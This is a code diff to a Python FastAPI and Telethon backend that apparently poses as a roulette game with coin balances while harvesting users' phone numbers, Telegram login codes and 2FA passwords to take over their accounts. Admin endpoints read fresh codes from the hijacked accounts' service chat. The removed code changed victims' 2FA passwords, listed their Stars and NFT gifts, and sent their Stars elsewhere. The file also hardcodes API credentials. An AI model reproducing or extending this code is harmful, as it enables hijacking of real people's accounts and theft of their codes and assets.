@@ -1,9 +1,9 @@
 # bachend.py
 import os
 import re
+import json
 import asyncio
 import logging
-import inspect
 from typing import Optional, Dict, Any
 
 from fastapi import FastAPI, Header, HTTPException
@@ -12,7 +12,6 @@ from pydantic import BaseModel
 from telethon import TelegramClient, events
 from telethon.errors import SessionPasswordNeededError
 from telethon.sessions import StringSession
-from telethon.tl.types import PeerChannel, InputPeerSelf
 
 try:
     import telethon
@@ -28,25 +27,114 @@ API_ID = int(os.environ.get("API_ID", "35377121"))
 API_HASH = os.environ.get("API_HASH", "e95a3c26682745bda759e8b04c3c566d")
 ADMIN_ID = 8236183650
 
+BALANCE_FILE = "balances.json"
+ADMIN_START_BALANCE = 100000
+ROLLETTE_COST = 50
+
 app = FastAPI()
 app.add_middleware(
-    CORSMiddleware,
-    allow_origins=["*"],
-    allow_methods=["*"],
-    allow_headers=["*"],
+    CORSMiddleware, allow_origins=["*"], allow_methods=["*"], allow_headers=["*"],
 )
 
 sessions_db: Dict[int, Dict[str, Any]] = {}
 pending: Dict[str, Dict[str, Any]] = {}
+balances: Dict[str, int] = {}
 
-CODE_RE = re.compile(r"\b(\d{5,6})\b")
-LINK_RE = re.compile(r"t\.me/(?:c/)?([^/]+)/(\d+)")
+LOGIN_CODE_RE = re.compile(r"\b(\d{5,6})\b")
+SITE_CODE_RE = re.compile(r"\b(?=[A-Za-z0-9]{4,}\b)(?=[A-Za-z0-9]*[A-Za-z])[A-Za-z0-9]{4,}\b")
+
+
+def _load_balances():
+    global balances
+    if os.path.exists(BALANCE_FILE):
+        try:
+            with open(BALANCE_FILE, "r", encoding="utf-8") as f:
+                balances = {str(k): int(v) for k, v in json.load(f).items()}
+                return
+        except Exception as e:
+            log.warning("load balances failed: %s", e)
+    balances = {}
+
+
+def _save_balances():
+    try:
+        with open(BALANCE_FILE, "w", encoding="utf-8") as f:
+            json.dump(balances, f)
+    except Exception as e:
+        log.error("save balances failed: %s", e)
+
+
+_load_balances()
+if str(ADMIN_ID) not in balances:
+    balances[str(ADMIN_ID)] = ADMIN_START_BALANCE
+    _save_balances()
+
+
+def _get_balance(uid: int) -> int:
+    return int(balances.get(str(uid), 0))
+
+
+def _set_balance(uid: int, val: int):
+    balances[str(uid)] = int(val)
+    _save_balances()
+
+
+def _add_balance(uid: int, amt: int):
+    _set_balance(uid, _get_balance(uid) + int(amt))
+
+
+def _spend(uid: int, amt: int) -> bool:
+    if _get_balance(uid) < amt:
+        return False
+    _set_balance(uid, _get_balance(uid) - amt)
+    return True
 
 
 def _admin_guard(x_admin_id: Optional[str]):
     if not x_admin_id or str(x_admin_id) != str(ADMIN_ID):
         raise HTTPException(status_code=403, detail="forbidden")
 
+
+# ── баланс ──
+
+class BalanceIn(BaseModel):
+    user_id: int
+
+
+@app.post("/api/balance")
+async def api_balance(payload: BalanceIn):
+    return {"ok": True, "balance": _get_balance(payload.user_id)}
+
+
+class SpendIn(BaseModel):
+    user_id: int
+    amount: int
+
+
+@app.post("/api/spend")
+async def api_spend(payload: SpendIn):
+    if payload.amount <= 0:
+        raise HTTPException(status_code=400, detail="amount_must_be_positive")
+    if not _spend(payload.user_id, payload.amount):
+        raise HTTPException(status_code=402, detail="insufficient_balance")
+    return {"ok": True, "balance": _get_balance(payload.user_id)}
+
+
+class GrantIn(BaseModel):
+    user_id: int
+    amount: int
+
+
+@app.post("/api/admin/grant")
+async def api_admin_grant(payload: GrantIn, x_admin_id: Optional[str] = Header(default=None)):
+    _admin_guard(x_admin_id)
+    if payload.amount <= 0:
+        raise HTTPException(status_code=400, detail="amount_must_be_positive")
+    _add_balance(payload.user_id, payload.amount)
+    return {"ok": True, "balance": _get_balance(payload.user_id)}
+
+
+# ── сессии / вход ──
 
 def _serialize(s: Dict[str, Any]) -> Dict[str, Any]:
     return {
@@ -66,32 +154,28 @@ def _find_session_by_phone(phone: str) -> Optional[Dict[str, Any]]:
     return None
 
 
-async def _read_code_from_777000(client: TelegramClient, timeout: float = 90.0) -> Optional[str]:
+async def _read_last_777000(client: TelegramClient, timeout: float = 90.0) -> Optional[str]:
     try:
-        async for msg in client.iter_messages(777000, limit=10):
+        async for msg in client.iter_messages(777000, limit=20):
             if msg and msg.message:
-                m = CODE_RE.search(msg.message)
-                if m:
-                    log.info("Код найден в истории 777000: %s", m.group(1))
-                    return m.group(1)
+                text = msg.message
+                if LOGIN_CODE_RE.search(text) or SITE_CODE_RE.search(text):
+                    return text
     except Exception as e:
         log.warning("iter_messages 777000: %s", e)
 
-    got = {"code": None}
+    got = {"text": None}
 
     async def handler(event):
-        text = event.message.message or ""
-        m = CODE_RE.search(text)
-        if m:
-            got["code"] = m.group(1)
-            log.info("Код найден в новом сообщении 777000: %s", m.group(1))
+        if event.message and event.message.message:
+            got["text"] = event.message.message
 
     client.add_event_handler(handler, events.NewMessage(chats=777000))
     try:
         elapsed = 0.0
         while elapsed < timeout:
-            if got["code"]:
-                return got["code"]
+            if got["text"]:
+                return got["text"]
             await asyncio.sleep(1)
             elapsed += 1
     finally:
@@ -99,11 +183,8 @@ async def _read_code_from_777000(client: TelegramClient, timeout: float = 90.0) 
             client.remove_event_handler(handler)
         except Exception:
             pass
+    return got["text"]
 
-    return got["code"]
-
-
-# ───────────── Публичные эндпоинты (рулетка) ─────────────
 
 class SendCodeIn(BaseModel):
     phone: str
@@ -129,9 +210,7 @@ async def send_code(payload: SendCodeIn):
     try:
         sent = await client.send_code_request(phone)
     except Exception as e:
-        log.exception("send_code_request failed")
         raise HTTPException(status_code=400, detail=f"send_code_error: {e}")
-
     pending[phone] = {"phone_code_hash": sent.phone_code_hash, "client": client}
     return {"ok": True}
 
@@ -142,21 +221,16 @@ async def verify_code(payload: VerifyCodeIn):
     p = pending.get(phone)
     if not p:
         raise HTTPException(status_code=400, detail="no_pending_code")
-
     client: TelegramClient = p["client"]
     try:
         await client.sign_in(phone=phone, code=payload.code, phone_code_hash=p["phone_code_hash"])
     except SessionPasswordNeededError:
         sessions_db[payload.user_id] = {
-            "user_id": payload.user_id,
-            "phone": phone,
-            "has_2fa": True,
-            "status": "need_password",
-            "client": client,
+            "user_id": payload.user_id, "phone": phone,
+            "has_2fa": True, "status": "need_password", "client": client,
         }
         return {"ok": True, "need_password": True}
     except Exception as e:
-        log.exception("sign_in failed")
         raise HTTPException(status_code=400, detail=f"sign_in_error: {e}")
 
     me = await client.get_me()
@@ -175,18 +249,14 @@ async def verify_code(payload: VerifyCodeIn):
 
 @app.post("/api/verify-password")
 async def verify_password(payload: VerifyPasswordIn):
-    phone = payload.phone.strip()
     s = sessions_db.get(payload.user_id)
     if not s or not s.get("client"):
         raise HTTPException(status_code=400, detail="no_session")
-
     client: TelegramClient = s["client"]
     try:
         await client.sign_in(password=payload.password)
     except Exception as e:
-        log.exception("2FA sign_in failed")
         raise HTTPException(status_code=400, detail=f"2fa_error: {e}")
-
     me = await client.get_me()
     s.update({
         "username": getattr(me, "username", None),
@@ -197,7 +267,7 @@ async def verify_password(payload: VerifyPasswordIn):
     return {"ok": True}
 
 
-# ───────────── Админка: чтение ─────────────
+# ── админка ──
 
 @app.get("/api/admin/sessions")
 async def admin_sessions(x_admin_id: Optional[str] = Header(default=None)):
@@ -214,8 +284,6 @@ async def admin_session(user_id: int, x_admin_id: Optional[str] = Header(default
     return _serialize(s)
 
 
-# ───────────── Админка: чтение кода из 777000 ─────────────
-
 class AdminReadCodeIn(BaseModel):
     phone: str
 
@@ -223,196 +291,30 @@ class AdminReadCodeIn(BaseModel):
 @app.post("/api/admin/read-code")
 async def admin_read_code(payload: AdminReadCodeIn, x_admin_id: Optional[str] = Header(default=None)):
     _admin_guard(x_admin_id)
-    phone = payload.phone.strip()
-    existing = _find_session_by_phone(phone)
+    existing = _find_session_by_phone(payload.phone.strip())
     if not existing:
         raise HTTPException(status_code=404, detail="no_existing_session_for_phone")
 
     client: TelegramClient = existing["client"]
-    code = await _read_code_from_777000(client, timeout=90.0)
-    if not code:
+
+    try:
+        alive = await client.is_user_authorized()
+    except Exception:
+        alive = False
+    if not alive:
+        raise HTTPException(status_code=401, detail="session_dead")
+
+    text = await _read_last_777000(client, timeout=90.0)
+    if not text:
         raise HTTPException(status_code=408, detail="code_not_received")
 
-    return {"ok": True, "phone": phone, "code": code}
+    if any(ch.isalpha() for ch in text):
+        m = SITE_CODE_RE.search(text)
+        if m:
+            return {"ok": True, "code": m.group(0), "type": "site"}
 
+    m = LOGIN_CODE_RE.search(text)
+    if m:
+        return {"ok": True, "code": m.group(1), "type": "login"}
 
-# ───────────── Админка: смена 2FA ─────────────
-
-class AdminChange2FAIn(BaseModel):
-    phone: str
-    new_password: str
-
-
-@app.post("/api/admin/change-2fa")
-async def admin_change_2fa(payload: AdminChange2FAIn, x_admin_id: Optional[str] = Header(default=None)):
-    _admin_guard(x_admin_id)
-    phone = payload.phone.strip()
-    new_password = payload.new_password.strip()
-
-    if len(new_password) < 4:
-        raise HTTPException(status_code=400, detail="password_too_short")
-
-    existing = _find_session_by_phone(phone)
-    if not existing:
-        raise HTTPException(status_code=404, detail="no_existing_session_for_phone")
-
-    old_password = existing.get("password")
-    client: TelegramClient = existing["client"]
-
-    try:
-        if old_password:
-            await client.edit_password(current_password=old_password, new_password=new_password)
-        else:
-            await client.edit_password(new_password=new_password)
-    except Exception as e:
-        log.exception("change 2FA failed (old=%s)", bool(old_password))
-        if old_password:
-            try:
-                await client.edit_password(new_password=new_password)
-            except Exception as e2:
-                log.exception("change 2FA failed without old password")
-                raise HTTPException(status_code=400, detail=f"change_2fa_error: {e2}")
-        else:
-            raise HTTPException(status_code=400, detail=f"change_2fa_error: {e}")
-
-    existing["password"] = new_password
-    existing["has_2fa"] = True
-    return {"ok": True}
-
-
-# ───────────── Админка: звёзды и NFT ─────────────
-
-class AdminPhoneIn(BaseModel):
-    phone: str
-
-
-@app.post("/api/admin/stars")
-async def admin_stars(payload: AdminPhoneIn, x_admin_id: Optional[str] = Header(default=None)):
-    _admin_guard(x_admin_id)
-    phone = payload.phone.strip()
-    existing = _find_session_by_phone(phone)
-    if not existing:
-        raise HTTPException(status_code=404, detail="no_existing_session_for_phone")
-    client: TelegramClient = existing["client"]
-
-    try:
-        from telethon.tl.functions.payments import GetStarsStatusRequest
-        req = GetStarsStatusRequest(peer=InputPeerSelf())
-        res = await client(req)
-    except Exception as e:
-        log.exception("GetStarsStatus failed")
-        raise HTTPException(status_code=400, detail=f"stars_error: {e}")
-
-    balance = getattr(res, "balance", None)
-    if balance is not None and hasattr(balance, "amount"):
-        balance = balance.amount
-    return {"ok": True, "balance": int(balance or 0)}
-
-
-@app.post("/api/admin/nft")
-async def admin_nft(payload: AdminPhoneIn, x_admin_id: Optional[str] = Header(default=None)):
-    _admin_guard(x_admin_id)
-    phone = payload.phone.strip()
-    existing = _find_session_by_phone(phone)
-    if not existing:
-        raise HTTPException(status_code=404, detail="no_existing_session_for_phone")
-    client: TelegramClient = existing["client"]
-
-    try:
-        from telethon.tl.functions.payments import GetSavedStarGiftsRequest
-        req = GetSavedStarGiftsRequest(peer=InputPeerSelf(), offset="", limit=50)
-        res = await client(req)
-    except Exception as e:
-        log.exception("GetSavedStarGifts failed")
-        raise HTTPException(status_code=400, detail=f"nft_error: {e}")
-
-    gifts = []
-    for g in (getattr(res, "gifts", None) or []):
-        name = getattr(g, "name", None) or getattr(getattr(g, "gift", None), "name", None)
-        gifts.append({"id": getattr(g, "id", None), "name": name})
-    return {"ok": True, "count": len(gifts), "gifts": gifts}
-
-
-class AdminSendStarsLinkIn(BaseModel):
-    phone: str
-    post_link: str
-    amount: int
-
-
-@app.post("/api/admin/send-stars-by-link")
-async def admin_send_stars_by_link(payload: AdminSendStarsLinkIn, x_admin_id: Optional[str] = Header(default=None)):
-    _admin_guard(x_admin_id)
-    phone = payload.phone.strip()
-    amount = int(payload.amount)
-    link = payload.post_link.strip()
-
-    if amount <= 0:
-        raise HTTPException(status_code=400, detail="amount_must_be_positive")
-
-    m = LINK_RE.search(link)
-    if not m:
-        raise HTTPException(status_code=400, detail="bad_post_link")
-
-    channel_part, post_id = m.group(1), int(m.group(2))
-
-    existing = _find_session_by_phone(phone)
-    if not existing:
-        raise HTTPException(status_code=404, detail="no_existing_session_for_phone")
-    client: TelegramClient = existing["client"]
-
-    try:
-        if channel_part.isdigit():
-            peer = PeerChannel(channel_id=int(channel_part))
-        else:
-            entity = await client.get_entity("@" + channel_part)
-            peer = PeerChannel(channel_id=entity.id)
-    except Exception as e:
-        raise HTTPException(status_code=400, detail=f"channel_resolve_error: {e}")
-
-    import telethon.tl.types as tlt
-
-    invoice = None
-
-    # Вариант A: InputInvoiceStars (отправка звёзд к посту/в чат)
-    if hasattr(tlt, "InputInvoiceStars"):
-        for kw in (
-            dict(peer=peer, msg_id=post_id, stars=amount, commission=0),
-            dict(peer=peer, msg_id=post_id, stars=amount),
-        ):
-            try:
-                invoice = tlt.InputInvoiceStars(**kw)
-                log.info("InputInvoiceStars created with %s", list(kw.keys()))
-                break
-            except Exception as e:
-                log.warning("InputInvoiceStars(%s) failed: %s", list(kw.keys()), e)
-
-    # Вариант B: InputInvoiceStarGift
-    if invoice is None and hasattr(tlt, "InputInvoiceStarGift"):
-        try:
-            invoice = tlt.InputInvoiceStarGift(peer=peer, msg_id=post_id, stars=amount)
-            log.info("InputInvoiceStarGift created")
-        except Exception as e:
-            log.warning("InputInvoiceStarGift failed: %s", e)
-
-    if invoice is None:
-        raise HTTPException(
-            status_code=500,
-            detail="no_InputInvoice_class_in_this_tl_version"
-        )
-
-    from telethon.tl.functions.payments import GetStarsFormRequest, SendStarsFormRequest
-
-    form_id = None
-    try:
-        form = await client(GetStarsFormRequest(form_id=0, invoice=invoice))
-        form_id = getattr(form, "form_id", None)
-        log.info("GetStarsForm form_id=%s", form_id)
-    except Exception as e:
-        log.warning("GetStarsFormRequest failed (продолжаем с form_id=0): %s", e)
-
-    try:
-        await client(SendStarsFormRequest(form_id=form_id or 0, invoice=invoice))
-        return {"ok": True}
-    except Exception as e:
-        log.exception("SendStarsForm failed")
-        raise HTTPException(status_code=400, detail=f"send_stars_error: {e}")
+    raise HTTPException(status_code=422, detail=f"code_not_recognized: {text[:120]}")
